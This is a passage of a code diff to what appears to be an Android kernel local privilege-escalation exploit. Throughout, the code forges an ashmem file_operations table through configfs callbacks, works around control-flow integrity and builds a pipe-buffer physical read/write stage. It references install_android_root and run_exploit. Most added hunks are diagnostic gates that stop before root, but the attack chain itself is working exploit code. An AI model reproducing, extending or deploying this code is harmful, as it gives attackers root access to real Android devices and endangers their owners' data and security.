+    (defined(RMG_DIAG_CFI_PHYSRW_PROOF_ONLY) && \
+     RMG_DIAG_CFI_PHYSRW_PROOF_ONLY)
+    int cfi_gate_pass = route_signal && canary_complete && !canary_mutated &&
+                        fops_readback_ok && fops_slots_readback_ok;
+    route_signal = cfi_gate_pass;
+    if (!cfi_gate_pass && !cfi_last_step)
+      cfi_last_step = 43;
+    rmg_diag_checkpoint("uclamp-cfi-only-gate", cfi_gate_pass,
+                        fops_slot_mismatch_mask);
+    pr_info("readiness-trigger-cfi-only-gate attempt=%d pass=%d "
+            "canary_mutated=%d canary_complete=%d fops=%d slots=%d "
+            "mismatch=%08x\n",
+            route_attempt, cfi_gate_pass, canary_mutated, canary_complete,
+            fops_readback_ok, fops_slots_readback_ok,
+            fops_slot_mismatch_mask);
+#else
     /* This build always stops here. Even a positive readback only records
      * evidence; it never authorizes CFI, pipe physical-RW, or root. */
     rmg_diag_checkpoint("uclamp-trigger-stop-before-cfi", canary_mutated,
@@ -4450,12 +6119,17 @@ void do_readiness_pause_route(void) {
     cfi_last_step = 42;
     cfi_last_errno = 0;
     route_signal = 0;
+    pr_info("readiness-trigger-safety-stop attempt=%d step=42 cfi_entered=0 "
+            "physrw=disabled root=disabled\n", route_attempt);
+#endif
 #endif
 #if defined(RMG_DIAG_COW_ONLY) && RMG_DIAG_COW_ONLY
     route_signal = 0;
 #endif
 #if defined(RMG_DIAG_PI_PROBE_ONLY) && RMG_DIAG_PI_PROBE_ONLY && \
-    !(defined(RMG_DIAG_CFI_ONLY) && RMG_DIAG_CFI_ONLY)
+    !(defined(RMG_DIAG_CFI_ONLY) && RMG_DIAG_CFI_ONLY) && \
+    !(defined(RMG_DIAG_CFI_PHYSRW_PROOF_ONLY) && \
+      RMG_DIAG_CFI_PHYSRW_PROOF_ONLY)
     /* A successful PI trigger is diagnostic only: do not enter CFI, pipe
      * physical-RW, or root installation on this build. */
     route_signal = 0;
@@ -4470,11 +6144,20 @@ void do_readiness_pause_route(void) {
       /* The readiness bitmap is no longer needed after the walk. Shrink the
        * shell uid's pipe-page charge before allocating the much larger
        * physrw reclaim population. */
+#if defined(RMG_DIAG_CFI_ONLY) && RMG_DIAG_CFI_ONLY && \
+    RMG_DIAG_CFI_FOPS_PREWRITE_READBACK
+      /* Keep the route-created descriptors alive until the prewrite fops
+       * readbacks and the CFI-only stage complete. Candidate C measured the
+       * table before the cleanup below; Candidates F/G measured EOF after it. */
+      pr_info("CFI-only prewrite diagnostic: preserving route descriptors "
+              "through fops and CFI checks\n");
+#else
       route_craft_close_all();
       int probe_fd = open(ashmem_path, O_RDWR | O_CLOEXEC);
       pr_info("fops probe: open fd=%d errno=%d\n", probe_fd, errno);
       if (probe_fd >= 0)
         close(probe_fd);
+#endif
 
       if (skip_cfi_stage) {
         route_verified = 1;
@@ -4500,11 +6183,12 @@ void do_readiness_pause_route(void) {
                         cfi_last_errno);
 #endif
 
-    if (route_verified || cfi_dirty_seen) {
+    if (route_verified || cfi_dirty_seen ||
+        __atomic_load_n(&fops_backing_retention_required, __ATOMIC_ACQUIRE)) {
       break;
     }
     pr_info("readiness-cow cfi miss attempt=%d/%d step=%d errno=%d\n",
-            route_attempt, PSELECT_CFI_ROUTE_ATTEMPTS, cfi_last_step,
+            route_attempt, RMG_DIAG_READINESS_ROUTE_ATTEMPTS, cfi_last_step,
             cfi_last_errno);
   }
 #if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
@@ -4586,6 +6270,10 @@ void do_pselect_fake_lock_route(void) {
 
     int route_signal = calls > 0 && success > 0;
     if (route_signal) {
+      __atomic_store_n(&fops_backing_retention_required, 1,
+                       __ATOMIC_RELEASE);
+    }
+    if (route_signal) {
       if (skip_cfi_stage) {
         route_verified = 1;
         cfi_last_step = 0;
@@ -4605,7 +6293,8 @@ void do_pselect_fake_lock_route(void) {
     close(pipefd[0]);
     close(pipefd[1]);
 
-    if (route_verified || cfi_dirty_seen) {
+    if (route_verified || cfi_dirty_seen ||
+        __atomic_load_n(&fops_backing_retention_required, __ATOMIC_ACQUIRE)) {
       break;
     }
     pr_info("pselect cfi miss attempt=%d/%d step=%d errno=%d; refreshing FOPS page\n",
@@ -4732,6 +6421,77 @@ int install_child_root(int fd) {
 }
 
 #if defined(RMG_DIAG_FOPS_READBACK_ONLY) && RMG_DIAG_FOPS_READBACK_ONLY
+static int try_fake_fops_slots_readback(uint32_t *mismatch_mask_out,
+                                        uint64_t expected_llseek) {
+  static const char *const names[] = {
+    "owner", "llseek", "read", "write", "flush",
+  };
+  const uintptr_t offsets[] = {
+    FOPS_OWNER_OFF, FOPS_LLSEEK_OFF, FOPS_READ_OFF, FOPS_WRITE_OFF,
+    FOPS_FLUSH_OFF,
+  };
+  const uint64_t expected[] = {
+    0,
+    expected_llseek,
+    text_addr(CONFIGFS_READ_FILE_CFI),
+    text_addr(CONFIGFS_WRITE_BIN_FILE_CFI),
+    0,
+  };
+  const uint64_t llseek_seed =
+      fake_w0 + FAKE_WAITER_PI_TREE_ENTRY_OFF;
+  uint32_t mismatch_mask = 0;
+
+  for (size_t i = 0; i < sizeof(offsets) / sizeof(offsets[0]); i++) {
+    uint64_t observed = 0;
+    uintptr_t target = fake_fops + offsets[i];
+    errno = 0;
+    ssize_t n = configfs_read_once(-1, target, &observed, sizeof(observed));
+    int read_errno = errno;
+    int match = n == (ssize_t)sizeof(observed) && observed == expected[i];
+    if (!match)
+      mismatch_mask |= (uint32_t)1u << i;
+    pr_info("fops-slot-readback index=%zu name=%s target=%016zx ret=%zd "
+            "errno=%d observed=%016llx expected=%016llx match=%d",
+            i, names[i], target, n, read_errno,
+            (unsigned long long)observed,
+            (unsigned long long)expected[i], match);
+    if (i == 1) {
+      pr_info(" seed=%016llx matches_seed=%d",
+              (unsigned long long)llseek_seed,
+              n == (ssize_t)sizeof(observed) && observed == llseek_seed);
+    }
+    pr_info("\n");
+    rmg_diag_checkpoint("fops-slot", (unsigned long long)i, observed);
+  }
+
+  int all_match = mismatch_mask == 0;
+  if (mismatch_mask_out)
+    *mismatch_mask_out = mismatch_mask;
+  pr_info("fops-slots-readback pass=%d mismatch_mask=%08x\n",
+          all_match, mismatch_mask);
+  rmg_diag_checkpoint("fops-slots", all_match, mismatch_mask);
+  return all_match;
+}
+
+#if RMG_DIAG_CFI_FOPS_READBACK_STOP || \
+    RMG_DIAG_CFI_FOPS_PREWRITE_READBACK
+static int try_fake_fops_flush_readback(const char *phase) {
+  uint64_t observed = 0;
+  uintptr_t target = fake_fops + FOPS_FLUSH_OFF;
+  errno = 0;
+  ssize_t n = configfs_read_once(-1, target, &observed, sizeof(observed));
+  int read_errno = errno;
+  int match = n == (ssize_t)sizeof(observed) && observed == 0;
+  pr_info("cfi-%s flush readback ret=%zd errno=%d observed=%016llx "
+          "expected=0000000000000000 match=%d\n",
+          phase, n, read_errno, (unsigned long long)observed, match);
+  rmg_diag_checkpoint_text("cfi-flush-readback",
+                           (unsigned long long)(long long)n, observed,
+                           phase);
+  return match;
+}
+#endif
+
 static int try_ashmem_fops_readback(void) {
   uint64_t observed_fops = 0;
   uintptr_t fops_slot = canon_addr(ASHMEM_MISC_FOPS);
@@ -4756,25 +6516,63 @@ static int try_ashmem_fops_readback(void) {
     cfi_last_errno = 0;
     return 0;
   }
+  __atomic_store_n(&fops_backing_retention_required, 1, __ATOMIC_RELEASE);
   cfi_last_step = 0;
   cfi_last_errno = 0;
   return 1;
 }
 #endif
 
+#if RMG_DIAG_CFI_FOPS_PREWRITE_READBACK
+static int try_cfi_prewrite_fops_readback(const char *phase,
+                                          uint32_t *mismatch_mask_out) {
+  uint32_t mismatch_mask = 0;
+  int pointer_ok = try_ashmem_fops_readback();
+  int slots_ok = pointer_ok ?
+      try_fake_fops_slots_readback(&mismatch_mask,
+                                   canon_addr(ASHMEM_MISC_FOPS)) : 0;
+  int all_ok = pointer_ok && slots_ok;
+  int saved_errno = errno;
+
+  pr_info("cfi-%s prewrite fops readback pointer=%d slots=%d "
+          "mismatch=%08x errno=%d\n",
+          phase, pointer_ok, slots_ok, mismatch_mask, saved_errno);
+  rmg_diag_checkpoint_text("cfi-prewrite-fops", all_ok, mismatch_mask,
+                           phase);
+  if (mismatch_mask_out)
+    *mismatch_mask_out = mismatch_mask;
+  errno = saved_errno;
+  return all_ok;
+}
+#endif
+
 int try_cfi_stage(void) {
-#if defined(RMG_DIAG_UCLAMP_TRIGGER_ONLY) && RMG_DIAG_UCLAMP_TRIGGER_ONLY
+  /* The caller reaches this stage only after a route may have redirected the
+   * global fops pointer. The run_exploit dispatcher starts the keeper after
+   * this route returns, before any top-level exit can release these mappings. */
+  __atomic_store_n(&fops_backing_retention_required, 1, __ATOMIC_RELEASE);
+#if defined(RMG_DIAG_UCLAMP_TRIGGER_ONLY) && \
+    RMG_DIAG_UCLAMP_TRIGGER_ONLY && \
+    (!defined(RMG_DIAG_CFI_ONLY) || !RMG_DIAG_CFI_ONLY) && \
+    (!defined(RMG_DIAG_CFI_PHYSRW_PROOF_ONLY) || \
+     !RMG_DIAG_CFI_PHYSRW_PROOF_ONLY)
   cfi_last_step = 42;
   cfi_last_errno = 0;
   pr_warning("uclamp-trigger-only guard: refusing CFI stage\n");
   return 0;
-#elif defined(RMG_DIAG_FOPS_READBACK_ONLY) && RMG_DIAG_FOPS_READBACK_ONLY
+#elif defined(RMG_DIAG_FOPS_READBACK_ONLY) && \
+    RMG_DIAG_FOPS_READBACK_ONLY && \
+    (!defined(RMG_DIAG_CFI_ONLY) || !RMG_DIAG_CFI_ONLY) && \
+    (!defined(RMG_DIAG_CFI_PHYSRW_PROOF_ONLY) || \
+     !RMG_DIAG_CFI_PHYSRW_PROOF_ONLY)
   /* Read only ashmem_misc.fops through the existing configfs read callback.
    * Do not attempt the CFI write, pipe physical-RW, or root stages. */
   return try_ashmem_fops_readback();
 #else
 #if defined(RMG_DIAG_PI_PROBE_ONLY) && RMG_DIAG_PI_PROBE_ONLY && \
-    !(defined(RMG_DIAG_CFI_ONLY) && RMG_DIAG_CFI_ONLY)
+    !(defined(RMG_DIAG_CFI_ONLY) && RMG_DIAG_CFI_ONLY) && \
+    !(defined(RMG_DIAG_CFI_PHYSRW_PROOF_ONLY) && \
+      RMG_DIAG_CFI_PHYSRW_PROOF_ONLY)
   cfi_last_step = 33;
   cfi_last_errno = 0;
   pr_warning("PI-probe-only guard: refusing CFI/root stages\n");
@@ -4784,7 +6582,24 @@ int try_cfi_stage(void) {
 #if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
   rmg_diag_checkpoint("cfi-stage-start", cfi_attempts, getpid());
 #endif
-  int fd = open_ashmem_device();
+  int fd = -1;
+  int cfi_write_attempted = 0;
+
+#if RMG_DIAG_CFI_FOPS_PREWRITE_READBACK
+  /* Match Candidate C's order: verify the global pointer first, then its
+   * slots, before opening the descriptor that will carry the CFI write. */
+  uint32_t preopen_mismatch_mask = 0;
+  int preopen_readback_ok =
+      try_cfi_prewrite_fops_readback("preopen", &preopen_mismatch_mask);
+  int preopen_errno = errno;
+  if (!preopen_readback_ok) {
+    cfi_last_step = 48;
+    cfi_last_errno = preopen_errno;
+    goto fail;
+  }
+#endif
+
+  fd = open_ashmem_device();
 
   if (fd < 0) {
     cfi_last_step = 11;
@@ -4796,7 +6611,21 @@ int try_cfi_stage(void) {
     return 0;
   }
 
+#if RMG_DIAG_CFI_FOPS_PREWRITE_READBACK
+  /* Check whether creating the write descriptor changed the validated table. */
+  uint32_t postopen_mismatch_mask = 0;
+  int postopen_readback_ok =
+      try_cfi_prewrite_fops_readback("postopen", &postopen_mismatch_mask);
+  int postopen_errno = errno;
+  if (!postopen_readback_ok) {
+    cfi_last_step = 49;
+    cfi_last_errno = postopen_errno;
+    goto fail;
+  }
+#endif
+
   char payload[] = "CFI_FRIENDLY_CONFIGFS_BIN_WRITE_OK";
+  cfi_write_attempted = 1;
   ssize_t n =
     configfs_write_once(fd, binwrite_target, payload, sizeof(payload));
   int write_errno = errno;
@@ -4844,6 +6673,25 @@ int try_cfi_stage(void) {
     goto fail;
   }
 
+#if RMG_DIAG_CFI_FOPS_READBACK_STOP
+  /* This stop measures the fake table after the CFI write/read, before the
+   * post-CFI pipe preparation starts its second controlled-mm scan. The
+   * failure cleanup intentionally leaves the global fops pointer backed
+   * until reboot when no pipe physical-RW route exists. */
+  int flush_ok = try_fake_fops_flush_readback("postwrite");
+  uint32_t mismatch_mask = 0;
+  int slots_ok = flush_ok ?
+      try_fake_fops_slots_readback(&mismatch_mask,
+                                   text_addr(NOOP_LLSEEK_CFI)) : 0;
+  rmg_diag_checkpoint("cfi-postwrite-slots", slots_ok, mismatch_mask);
+  cfi_last_step = flush_ok && slots_ok ? 46 : 47;
+  cfi_last_errno = flush_ok && slots_ok ? 0 : errno;
+  pr_warning("post-CFI fops readback complete flush=%d slots=%d "
+             "mismatch=%08x; stopping before pipe preparation and root\n",
+             flush_ok, slots_ok, mismatch_mask);
+  goto fail;
+#endif
+
 #if defined(RMG_DIAG_PIPE_AFTER_CFI) && RMG_DIAG_PIPE_AFTER_CFI
   /* Run the pipe-page oracle only after the normal route has validated the
    * forged ashmem read callback. The main-route thread owns this preparation
@@ -4864,7 +6712,7 @@ int try_cfi_stage(void) {
   if (pipe_waited == 60000) {
     cfi_last_step = 36;
     cfi_last_errno = ETIMEDOUT;
-    pr_error("route-timed pipe diagnostic timed out\n");
+    pr_warning("route-timed pipe diagnostic timed out\n");
 #if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
     rmg_diag_checkpoint("pipe-after-cfi-timeout", pipe_waited, 0);
 #endif
@@ -4874,7 +6722,36 @@ int try_cfi_stage(void) {
   rmg_diag_checkpoint("cfi-stage-pipe-return", pipebuf_page_base,
                       pipe_waited);
 #endif
-#if RMG_DIAG_PIPE_PHYSRW_ONLY
+#if RMG_DIAG_PIPE_READONLY_PROOF_AFTER_CORRELATION
+  int pipe_readonly_ok = run_pipe_reclaim_readonly_proof(fd);
+  int pipe_readonly_errno = errno;
+  pr_warning("post-CFI pipe read-only proof complete ok=%d idx=%d; "
+             "scratch target-data writes and root installation skipped\n",
+             pipe_readonly_ok, pipebuf_pipe_idx);
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+  rmg_diag_checkpoint("pipe-readonly-proof-done", pipe_readonly_ok,
+                      pipebuf_pipe_idx);
+#endif
+  cfi_last_step = pipe_readonly_ok ? 46 : 47;
+  cfi_last_errno = pipe_readonly_ok ? 0 : pipe_readonly_errno;
+  goto fail;
+#elif defined(RMG_DIAG_PIPE_RECLAIM_AFTER_CFI_ONLY) && \
+    RMG_DIAG_PIPE_RECLAIM_AFTER_CFI_ONLY
+  /* Verify the candidate pipe-buffer identity and its unique live-pipe marker,
+   * then stop before scratch physical writes and root installation. */
+  int reclaim_correlation_ok = run_pipe_reclaim_diagnostic(fd);
+  int reclaim_correlation_errno = errno;
+  pr_warning("post-CFI pipe correlation diagnostic complete ok=%d idx=%d; "
+             "scratch physical read/write and root installation skipped\n",
+             reclaim_correlation_ok, pipebuf_pipe_idx);
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+  rmg_diag_checkpoint("pipe-reclaim-after-cfi-only-done",
+                      reclaim_correlation_ok, pipebuf_pipe_idx);
+#endif
+  cfi_last_step = reclaim_correlation_ok ? 44 : 45;
+  cfi_last_errno = reclaim_correlation_ok ? 0 : reclaim_correlation_errno;
+  goto fail;
+#elif RMG_DIAG_PIPE_PHYSRW_ONLY
   /* Return through fail cleanup before install_android_root() can run. */
 #if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
   rmg_diag_checkpoint("pipe-physrw-only-start", pipebuf_page_base,
@@ -4917,8 +6794,8 @@ int try_cfi_stage(void) {
 #endif
     cfi_last_step = 39;
     cfi_last_errno = ENODATA;
-    pr_error("route-timed pipe preparation returned no candidate page; "
-             "aborting before the root path\n");
+    pr_warning("route-timed pipe preparation returned no candidate page; "
+               "aborting before the root path\n");
     goto fail;
   }
 #if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
@@ -4958,8 +6835,13 @@ int try_cfi_stage(void) {
     }
     pr_warning("pipe physrw attempt=%d/%d failed\n", attempt + 1,
                PIPE_MAX_ATTEMPTS);
+    if (physrw_restore_attempted && !physrw_restore_ok) {
+      pr_error("pipe physrw scratch restoration failed; aborting retries "
+               "before the root path\n");
+      break;
+    }
     if (pipe_cache_gate_ok && physrw_read_ok && physrw_write_ok &&
-        physrw_read64_ok && physrw_write64_ok) {
+        physrw_read64_ok && physrw_write64_ok && physrw_restore_ok) {
       break;
     }
   }
@@ -5017,7 +6899,7 @@ fail:
 #if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
   rmg_diag_checkpoint("cfi-stage-fail", cfi_last_step, cfi_last_errno);
 #endif
-  {
+  if (cfi_write_attempted) {
     uint64_t original_fops_fail = data_addr(ASHMEM_FOPS);
     if (kaslr_done) {
       original_fops_fail = canon_addr(ASHMEM_FOPS);
@@ -5040,7 +6922,8 @@ fail:
     cfi_owner_ret = configfs_write_once(
         fd, fake_fops, &null_owner_fail, sizeof(null_owner_fail));
   }
-  SYSCHK(close(fd));
+  if (fd >= 0 && close(fd) < 0)
+    pr_warning("cfi failure cleanup close fd=%d errno=%d\n", fd, errno);
   return 0;
 #endif
 }
